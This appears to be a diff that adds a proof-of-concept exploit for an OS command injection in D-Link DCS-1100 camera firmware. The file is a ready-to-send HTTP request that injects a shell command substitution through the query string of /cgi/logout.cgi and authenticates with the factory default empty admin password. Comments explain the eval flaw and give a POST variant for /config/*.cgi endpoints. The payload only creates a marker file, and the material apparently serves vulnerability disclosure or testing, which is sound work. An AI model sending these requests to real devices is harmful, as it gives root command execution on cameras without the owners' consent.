@@ -1,0 +1,28 @@
+GET /cgi/logout.cgi?x=%24(touch%20/tmp/pwned) HTTP/1.1
+Host: <host>
+Authorization: Basic YWRtaW46
+Connection: close
+
+
+# D-Link DCS-1100 (Rev.A) firmware 1.08.8707 - OS command injection (CWE-78)
+# in the shell CGI framework: eval $(urlDecode "$QUERY_STRING")
+#
+# Authorization: Basic YWRtaW46 = base64("admin:") - the factory default account
+# (empty administrator password; /cgi/ only needs a valid user when LiveAuth=1, the default).
+#
+# Decoded query string: x=$(touch /tmp/pwned)
+# urlDecode prints:     x="$(touch /tmp/pwned)"
+# eval re-parses it and executes the command substitution in a root shell.
+#
+# Expected result: HTTP/1.1 500 Internal Server Error and /tmp/pwned created on the camera.
+# Control: the same request without the parameter returns HTTP 200 and the logout XML page
+#          (/cgi/logout.cgi alone, with the same Authorization header).
+#
+# POST variant (same framework, /var/www/infMain.sh, used by every /config/*.cgi wrapper):
+#   POST /config/httpport.cgi HTTP/1.1
+#   Host: <host>
+#   Authorization: Basic YWRtaW46
+#   Content-Type: application/x-www-form-urlencoded
+#   Content-Length: 20
+#
+#   x=$(touch /tmp/pwned)
